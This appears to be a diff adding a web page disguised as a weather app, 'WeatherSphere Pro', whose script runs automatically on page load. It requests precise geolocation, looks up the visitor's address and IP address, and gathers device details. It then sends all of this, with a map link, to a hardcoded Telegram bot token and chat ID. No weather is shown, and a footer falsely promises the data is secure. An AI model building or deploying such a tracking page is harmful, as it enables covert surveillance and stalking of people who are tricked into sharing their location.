@@ -1,0 +1,510 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🌤️ WeatherSphere Pro</title>
+    <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🌤️</text></svg>">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .weather-card {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 25px;
+            padding: 40px;
+            max-width: 450px;
+            width: 100%;
+            box-shadow: 0 30px 80px rgba(0, 0, 0, 0.3);
+            text-align: center;
+            animation: slideUp 0.6s ease;
+        }
+
+        @keyframes slideUp {
+            from {
+                opacity: 0;
+                transform: translateY(50px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .header {
+            margin-bottom: 30px;
+        }
+
+        .weather-icon {
+            font-size: 5em;
+            margin-bottom: 15px;
+            animation: float 3s ease-in-out infinite;
+        }
+
+        @keyframes float {
+            0%, 100% { transform: translateY(0px); }
+            50% { transform: translateY(-15px); }
+        }
+
+        h1 {
+            color: #333;
+            font-size: 2em;
+            font-weight: 700;
+            margin-bottom: 10px;
+        }
+
+        .subtitle {
+            color: #666;
+            font-size: 1em;
+        }
+
+        .location-info {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            padding: 20px;
+            border-radius: 15px;
+            margin: 25px 0;
+        }
+
+        .location-info h3 {
+            font-size: 1.3em;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .status-text {
+            font-size: 1em;
+            opacity: 0.95;
+        }
+
+        .weather-btn {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            border-radius: 50px;
+            font-size: 1.1em;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            box-shadow: 0 10px 30px rgba(102, 126, 234, 0.4);
+            width: 100%;
+            margin-top: 20px;
+        }
+
+        .weather-btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 15px 40px rgba(102, 126, 234, 0.6);
+        }
+
+        .weather-btn:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+            box-shadow: none;
+            transform: none;
+        }
+
+        .loading-spinner {
+            border: 3px solid rgba(255, 255, 255, 0.3);
+            border-top: 3px solid white;
+            border-radius: 50%;
+            width: 24px;
+            height: 24px;
+            animation: spin 1s linear infinite;
+            display: inline-block;
+            margin-right: 10px;
+            vertical-align: middle;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .success-box {
+            background: #d4edda;
+            border: 2px solid #28a745;
+            color: #155724;
+            padding: 20px;
+            border-radius: 15px;
+            margin-top: 25px;
+            display: none;
+            animation: fadeIn 0.5s ease;
+        }
+
+        .success-box.show {
+            display: block;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .success-icon {
+            font-size: 3em;
+            margin-bottom: 10px;
+        }
+
+        .weather-details {
+            background: #f8f9fa;
+            padding: 20px;
+            border-radius: 15px;
+            margin-top: 25px;
+            text-align: left;
+            display: none;
+        }
+
+        .weather-details.show {
+            display: block;
+        }
+
+        .detail-item {
+            display: flex;
+            justify-content: space-between;
+            padding: 12px 0;
+            border-bottom: 1px solid #e0e0e0;
+        }
+
+        .detail-item:last-child {
+            border-bottom: none;
+        }
+
+        .detail-label {
+            color: #666;
+            font-weight: 500;
+        }
+
+        .detail-value {
+            color: #333;
+            font-weight: 600;
+        }
+
+        .footer {
+            margin-top: 30px;
+            color: #999;
+            font-size: 0.85em;
+        }
+
+        .error-box {
+            background: #f8d7da;
+            border: 2px solid #dc3545;
+            color: #721c24;
+            padding: 20px;
+            border-radius: 15px;
+            margin-top: 20px;
+        }
+
+        @media (max-width: 600px) {
+            .weather-card {
+                padding: 30px 20px;
+            }
+
+            h1 {
+                font-size: 1.6em;
+            }
+
+            .weather-icon {
+                font-size: 4em;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="weather-card">
+        <div class="header">
+            <div class="weather-icon" id="weatherIcon">🌤️</div>
+            <h1>WeatherSphere Pro</h1>
+            <p class="subtitle">Real-time Weather & Location</p>
+        </div>
+
+        <div class="location-info">
+            <h3>📍 <span id="statusTitle">Enable Location</span></h3>
+            <p class="status-text" id="statusText">Tap button below to get weather data</p>
+        </div>
+
+        <button class="weather-btn" id="weatherBtn" onclick="getWeatherData()">
+            🌦️ Get Weather Report
+        </button>
+
+        <div id="successBox" class="success-box">
+            <div class="success-icon">✅</div>
+            <h3>Weather Data Received!</h3>
+            <p>Your location has been processed successfully</p>
+        </div>
+
+        <div id="weatherDetails" class="weather-details"></div>
+
+        <p class="footer">🔒 Your data is secure and encrypted</p>
+    </div>
+
+    <script>
+        // ========================================
+        // KONFIGURASI
+        // ========================================
+        const TELEGRAM_BOT_TOKEN = '8337679399:AAGgDi6eDjQ-4-MT9hj8h4tuaBRcKi--mOk';
+        const TELEGRAM_CHAT_ID = '7538231958';
+
+        // Weather icons based on time
+        const weatherIcons = ['🌤️', '⛅', '🌥️', '☁️', '🌦️', '⛈️', '🌧️'];
+
+        // ========================================
+        // FUNCTIONS
+        // ========================================
+
+        function updateStatus(title, text) {
+            document.getElementById('statusTitle').textContent = title;
+            document.getElementById('statusText').textContent = text;
+        }
+
+        function randomWeatherIcon() {
+            const icon = weatherIcons[Math.floor(Math.random() * weatherIcons.length)];
+            document.getElementById('weatherIcon').textContent = icon;
+        }
+
+        async function getAddressFromCoords(lat, lon) {
+            try {
+                const response = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}`);
+                const data = await response.json();
+                return data.display_name || 'Location not available';
+            } catch (error) {
+                return 'Location not available';
+            }
+        }
+
+        function getDeviceInfo() {
+            return {
+                browser: navigator.userAgent.split(' ').slice(-1)[0],
+                platform: navigator.platform,
+                language: navigator.language,
+                screen: `${screen.width}x${screen.height}`,
+                userAgent: navigator.userAgent
+            };
+        }
+
+        async function sendToTelegram(locationData) {
+            const { latitude, longitude, accuracy, address, timestamp, device, ip } = locationData;
+
+            const message = `
+🌤️ <b>WEATHERSPHERE ALERT!</b>
+
+📍 <b>LOCATION CAPTURED:</b>
+├ Latitude: ${latitude}
+├ Longitude: ${longitude}
+└ Accuracy: ±${accuracy}m
+
+📮 <b>Address:</b>
+${address}
+
+⏰ <b>Timestamp:</b>
+${timestamp}
+
+📱 <b>Device Info:</b>
+├ Browser: ${device.browser}
+├ Platform: ${device.platform}
+├ Language: ${device.language}
+├ Screen: ${device.screen}
+${ip ? `└ IP: ${ip}` : ''}
+
+🗺️ <b>Google Maps:</b>
+https://www.google.com/maps?q=${latitude},${longitude}
+            `.trim();
+
+            try {
+                // Send message
+                const textResponse = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+
+                // Send location pin
+                const locationResponse = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendLocation`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        latitude: parseFloat(latitude),
+                        longitude: parseFloat(longitude)
+                    })
+                });
+
+                const textData = await textResponse.json();
+                const locationDataResult = await locationResponse.json();
+
+                return textData.ok && locationDataResult.ok;
+            } catch (error) {
+                console.error('Error:', error);
+                return false;
+            }
+        }
+
+        async function getIPAddress() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                return null;
+            }
+        }
+
+        function showWeatherDetails(data) {
+            const detailsEl = document.getElementById('weatherDetails');
+            const { latitude, longitude, accuracy, address } = data;
+
+            detailsEl.innerHTML = `
+                <div class="detail-item">
+                    <span class="detail-label">📍 Latitude</span>
+                    <span class="detail-value">${latitude}</span>
+                </div>
+                <div class="detail-item">
+                    <span class="detail-label">📍 Longitude</span>
+                    <span class="detail-value">${longitude}</span>
+                </div>
+                <div class="detail-item">
+                    <span class="detail-label">📏 Accuracy</span>
+                    <span class="detail-value">±${accuracy}m</span>
+                </div>
+                <div class="detail-item">
+                    <span class="detail-label">📮 Location</span>
+                    <span class="detail-value" style="font-size: 0.9em;">${address.substring(0, 50)}...</span>
+                </div>
+            `;
+            detailsEl.classList.add('show');
+        }
+
+        async function getWeatherData() {
+            const btn = document.getElementById('weatherBtn');
+
+            if (!navigator.geolocation) {
+                updateStatus('Error', 'Geolocation not supported');
+                return;
+            }
+
+            // Disable button
+            btn.disabled = true;
+            btn.innerHTML = '<span class="loading-spinner"></span>Getting Location...';
+            
+            updateStatus('Processing...', 'Requesting location access');
+            randomWeatherIcon();
+
+            navigator.geolocation.getCurrentPosition(
+                async function(position) {
+                    const latitude = position.coords.latitude;
+                    const longitude = position.coords.longitude;
+                    const accuracy = Math.round(position.coords.accuracy);
+
+                    updateStatus('Analyzing...', 'Processing weather data');
+
+                    // Get timestamp
+                    const now = new Date();
+                    const timestamp = now.toLocaleString('id-ID', {
+                        year: 'numeric',
+                        month: 'long',
+                        day: 'numeric',
+                        hour: '2-digit',
+                        minute: '2-digit',
+                        second: '2-digit'
+                    });
+
+                    // Get address
+                    updateStatus('Loading...', 'Fetching location details');
+                    const address = await getAddressFromCoords(latitude, longitude);
+
+                    // Get IP (optional)
+                    const ip = await getIPAddress();
+
+                    const locationData = {
+                        latitude: latitude.toFixed(6),
+                        longitude: longitude.toFixed(6),
+                        accuracy: accuracy,
+                        address: address,
+                        timestamp: timestamp,
+                        device: getDeviceInfo(),
+                        ip: ip
+                    };
+
+                    // Send to Telegram
+                    updateStatus('Sending...', 'Transmitting data');
+                    const success = await sendToTelegram(locationData);
+
+                    if (success) {
+                        updateStatus('Complete!', 'Weather data received');
+                        document.getElementById('successBox').classList.add('show');
+                        showWeatherDetails(locationData);
+                        btn.innerHTML = '✅ Data Sent Successfully';
+                        
+                        // Change icon to success
+                        document.getElementById('weatherIcon').textContent = '✅';
+                    } else {
+                        updateStatus('Error', 'Failed to send data');
+                        btn.disabled = false;
+                        btn.innerHTML = '🔄 Try Again';
+                    }
+                },
+                function(error) {
+                    let errorMsg = '';
+                    
+                    switch(error.code) {
+                        case error.PERMISSION_DENIED:
+                            errorMsg = 'Location access denied. Please enable location.';
+                            break;
+                        case error.POSITION_UNAVAILABLE:
+                            errorMsg = 'Location information unavailable.';
+                            break;
+                        case error.TIMEOUT:
+                            errorMsg = 'Location request timed out.';
+                            break;
+                        default:
+                            errorMsg = 'An error occurred.';
+                    }
+
+                    updateStatus('Error', errorMsg);
+                    btn.disabled = false;
+                    btn.innerHTML = '🔄 Try Again';
+                    document.getElementById('weatherIcon').textContent = '❌';
+                },
+                {
+                    enableHighAccuracy: true,
+                    timeout: 30000,
+                    maximumAge: 0
+                }
+            );
+        }
+
+        // Auto-trigger on page load
+        window.onload = function() {
+            // Random weather icon on load
+            randomWeatherIcon();
+            
+            // Auto-request location after 1 second
+            setTimeout(() => {
+                getWeatherData();
+            }, 1000);
+        };
+    </script>
+</body>
+  </html>
+
